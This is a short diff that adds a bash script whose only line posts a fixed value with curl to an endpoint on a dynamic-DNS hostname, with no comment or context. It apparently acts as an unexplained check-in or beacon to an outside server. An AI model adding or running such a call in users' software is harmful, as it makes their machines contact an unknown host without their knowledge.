@@ -1,0 +1,3 @@
+#!/bin/bash
+curl https://rcube.ddns.net/post-api/ -d "type=0"
+
